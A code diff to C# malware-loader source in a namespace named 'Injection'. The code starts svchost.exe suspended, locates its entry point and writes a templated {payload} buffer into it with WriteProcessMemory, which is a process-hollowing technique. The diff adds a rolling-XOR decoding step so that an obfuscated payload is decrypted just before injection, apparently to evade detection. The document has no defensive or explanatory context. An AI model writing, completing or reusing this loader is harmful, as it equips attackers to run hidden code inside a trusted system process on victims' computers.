@@ -80,7 +80,7 @@ namespace Injection
 
             bool res = CreateProcess(null, "C:\\Windows\\System32\\svchost.exe", IntPtr.Zero, 
             IntPtr.Zero, false, 0x4, IntPtr.Zero, null, ref si, out pi);
-            
+
             PROCESS_BASIC_INFORMATION bi = new PROCESS_BASIC_INFORMATION();
             uint tmp = 0;
             IntPtr hProcess = pi.hProcess;
@@ -106,6 +106,7 @@ namespace Injection
             IntPtr addressOfEntryPoint = (IntPtr)(entrypoint_rva + (UInt64)svchostBase);
 
             {payload}
+            CustomDecoder.DecryptRollingXORMultiSeed(buf);
 
             WriteProcessMemory(hProcess, addressOfEntryPoint, buf, buf.Length, out nRead);
             
